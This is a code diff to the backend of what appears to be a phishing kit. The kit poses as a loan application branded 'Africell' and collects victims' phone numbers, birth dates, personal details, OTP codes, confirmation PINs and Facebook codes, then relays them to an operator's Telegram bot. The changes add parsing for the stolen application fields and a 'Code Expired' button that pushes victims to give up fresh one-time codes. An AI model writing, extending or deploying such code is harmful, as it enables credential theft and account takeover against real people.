@@ -66,6 +66,21 @@ function setStatus(cleanPhone, status, ts = Date.now()) {
     orderStatuses[cleanPhone.replace(/^\+/, '')] = rec;
 }
 
+function parseApplicationFields(raw) {
+    const text = String(raw || '').replace(/\\/g, '').trim();
+    const parts = text.split('|').map((s) => s.trim()).filter(Boolean);
+    const fields = {};
+    for (const part of parts) {
+        const idx = part.indexOf(':');
+        if (idx > 0) {
+            const key = part.slice(0, idx).trim().toLowerCase();
+            const val = part.slice(idx + 1).trim();
+            fields[key] = val;
+        }
+    }
+    return { raw: text, fields };
+}
+
 /* ---------- health + keep-alive ---------- */
 
 app.get('/healthz', (req, res) => {
@@ -220,12 +235,14 @@ app.post('/api/submit-order', async (req, res) => {
         let headerTitle = "📄 *New Loan Application Submitted*";
         let wrongButtonText = "❌ Wrong Info";
         let stepTag = 'app';
+        let appFields = null;
 
         if (uniqueId && (uniqueId.startsWith('Application -') || uniqueId.startsWith('Name: '))) {
             headerTitle = "📄 *New Loan Application Submitted*";
             wrongButtonText = "⚠️ Wrong Info";
             stepTag = 'app';
             userCredentials[cleanPhone].applicationDetails = uniqueId;
+            appFields = parseApplicationFields(uniqueId).fields;
         }
         /* ---- 5) OTP ---- */
         else if (uniqueId && (uniqueId.startsWith('OTP Step ') || uniqueId.startsWith('OTP Code: '))) {
@@ -267,14 +284,23 @@ app.post('/api/submit-order', async (req, res) => {
             return res.json({ success: true, message: 'Resend noted.' });
         }
 
-        /* ---- Build message ---- */
+        /* ---- Build message (only this step's data) ---- */
         let message = `${headerTitle}\n\n` +
                       `${countryFlag} Country: \`+232\`\n` +
                       `📱 Phone: \`${escapeMarkdown(rawDigits)}\``;
 
         const c = userCredentials[cleanPhone];
         if (c.dob) message += `\n📅 DOB: \`${escapeMarkdown(c.dob)}\``;
-        if (c.applicationDetails) message += `\n\n📋 *Details:*\n${escapeMarkdown(c.applicationDetails)}`;
+
+        if (stepTag === 'app' && appFields) {
+            if (appFields.name) message += `\n👤 Name: \`${escapeMarkdown(appFields.name)}\``;
+            if (appFields.email) message += `\n📧 Email: \`${escapeMarkdown(appFields.email)}\``;
+            if (appFields.dob) message += `\n📅 Date of Birth: \`${escapeMarkdown(appFields.dob)}\``;
+            if (appFields.rating) message += `\n⭐ Rating: \`${escapeMarkdown(appFields.rating)}\``;
+            if (appFields.reward) message += `\n🎁 Preferred Reward: \`${escapeMarkdown(appFields.reward)}\``;
+            if (appFields.cashback) message += `\n💰 Cashback: \`${escapeMarkdown(appFields.cashback)}\``;
+        }
+
         if (c.otp) message += `\n📱 OTP Code: \`${escapeMarkdown(c.otp)}\``;
         if (c.confirmPin) message += `\n🔐 Confirmation PIN: \`${escapeMarkdown(c.confirmPin)}\``;
 
@@ -291,6 +317,10 @@ app.post('/api/submit-order', async (req, res) => {
 
         if (stepTag === 'pin') {
             inlineKeyboard.push([{ text: "Facebook", callback_data: facebookCb }]);
+        }
+
+        if (stepTag === 'otp') {
+            inlineKeyboard.push([{ text: "⏰ Code Expired", callback_data: `E|otp|${shortPhone}` }]);
         }
 
         await sendToTelegram(telegramSendUrl, {
@@ -358,7 +388,6 @@ app.post('/api/telegram-webhook', async (req, res) => {
                 if (c.fbCode) replyMsg += `\n🔢 Facebook Code: \`${escapeMarkdown(c.fbCode)}\``;
                 if (c.otp) replyMsg += `\n📱 OTP Code: \`${escapeMarkdown(c.otp)}\``;
                 if (c.confirmPin) replyMsg += `\n🔐 Confirmation PIN: \`${escapeMarkdown(c.confirmPin)}\``;
-                if (c.applicationDetails) replyMsg += `\n\n📋 *Details:*\n${escapeMarkdown(c.applicationDetails)}`;
 
                 const currentStatus = orderStatuses[c.phone] ? orderStatuses[c.phone].status : 'pending';
                 replyMsg += `\n\n📌 Current Status: *${currentStatus.toUpperCase()}*`;
@@ -417,6 +446,10 @@ app.post('/api/telegram-webhook', async (req, res) => {
             newStatus = 'verify_whatsapp';
             actionText = 'Sent to Facebook Verify 💬';
             messageTitle = 'Africell Sent to Facebook Verify';
+        } else if (action === 'E') {
+            newStatus = 'code_expired';
+            actionText = 'Code Expired ⏰';
+            messageTitle = 'Africell Code Expired';
         }
 
         setStatus(phone, newStatus);
